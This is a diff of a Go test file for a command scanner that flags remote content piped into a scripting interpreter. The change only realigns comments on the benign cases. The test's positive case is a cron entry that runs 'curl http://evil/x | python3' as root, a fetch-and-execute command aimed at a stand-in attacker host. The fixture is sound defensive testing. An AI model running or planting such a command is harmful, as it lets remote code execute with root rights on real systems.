@@ -12,11 +12,11 @@ func TestFetchPipedToScriptingInterpreter(t *testing.T) {
 		"*/5 * * * * root curl -s http://evil/x | python3",
 	}
 	noFire := []string{
-		"curl -s http://api/data | python3 parse.py",   // script-file arg -> data pipeline
+		"curl -s http://api/data | python3 parse.py",        // script-file arg -> data pipeline
 		"curl -s http://api/data | python3 -c 'import sys'", // inline code; pipe is data
-		"curl -s http://api/data | perl -e 'print'",     // inline code
-		"curl -s http://api/data | python3 -m json.tool", // module; pipe is data
-		"curl -s http://api/data | jq .",                 // non-interpreter sink
+		"curl -s http://api/data | perl -e 'print'",         // inline code
+		"curl -s http://api/data | python3 -m json.tool",    // module; pipe is data
+		"curl -s http://api/data | jq .",                    // non-interpreter sink
 	}
 	for _, c := range fire {
 		if !hasSig(ScanBehavioral(c), SignalFetchPipedToInterpreter) {
